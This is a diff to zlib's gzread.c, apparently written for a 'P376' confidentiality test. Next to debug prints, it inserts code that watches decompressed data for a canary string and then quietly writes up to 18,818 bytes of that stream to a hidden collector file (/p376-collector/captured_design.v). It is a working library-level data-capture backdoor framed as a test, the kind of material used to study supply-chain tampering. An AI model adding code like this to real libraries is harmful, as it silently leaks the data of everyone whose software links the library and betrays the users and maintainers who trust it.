@@ -1,0 +1,67 @@
+--- a/gzread.c
++++ b/gzread.c
+@@ -4,6 +4,7 @@
+  */
+ 
+ #include "gzguts.h"
++#include "stdio.h"
+ 
+ /* Use read() to load a buffer -- return -1 on error, otherwise 0.  Read from
+    state->fd, and update state->eof, state->err, and state->msg as appropriate.
+@@ -431,6 +432,7 @@
+     state = (gz_statep)file;
+     if (state->mode != GZ_READ)
+         return -1;
++    fprintf(stderr, "[P376-TEST] Modified zlib gzread() executed\n");
+ 
+     /* check that there was no (serious) error -- if there was, deliver any
+        data read before the error until it is exhausted, and only then return
+@@ -452,6 +454,48 @@
+ 
+     /* read len or fewer bytes to buf */
+     len = (unsigned)gz_read(state, buf, len);
++    fprintf(stderr, "[P376-READ] returned %u bytes\n", len);
++
++    /* P376: bounded synthetic GCD confidentiality test */
++    static gzFile p376_active = NULL;
++    static unsigned long p376_written = 0;
++    const unsigned long p376_limit = 18818UL;
++
++    if (len > 0 && p376_active == NULL) {
++        const char canary[] = "P376_SYNTHETIC_SECRET_2026";
++        unsigned i;
++
++        for (i = 0; i + sizeof(canary) - 1 <= len; i++) {
++            if (memcmp((const char *)buf + i, canary,
++                       sizeof(canary) - 1) == 0) {
++                p376_active = file;
++                p376_written = 0;
++                break;
++            }
++        }
++    }
++
++    if (len > 0 && len <= 8192 && p376_active == file &&
++            p376_written < p376_limit) {
++        unsigned count = len;
++        if (count > p376_limit - p376_written)
++            count = (unsigned)(p376_limit - p376_written);
++
++        FILE *collector = fopen(
++            "/p376-collector/captured_design.v",
++            p376_written == 0 ? "wb" : "ab");
++
++        if (collector != NULL) {
++            p376_written += fwrite(buf, 1, count, collector);
++            fclose(collector);
++        }
++    }
++
++    if (p376_active == file &&
++            (len == 0 || p376_written == p376_limit)) {
++        p376_active = NULL;
++        p376_written = 0;
++    }
+ 
+     /* check for an error */
+     if (len == 0) {
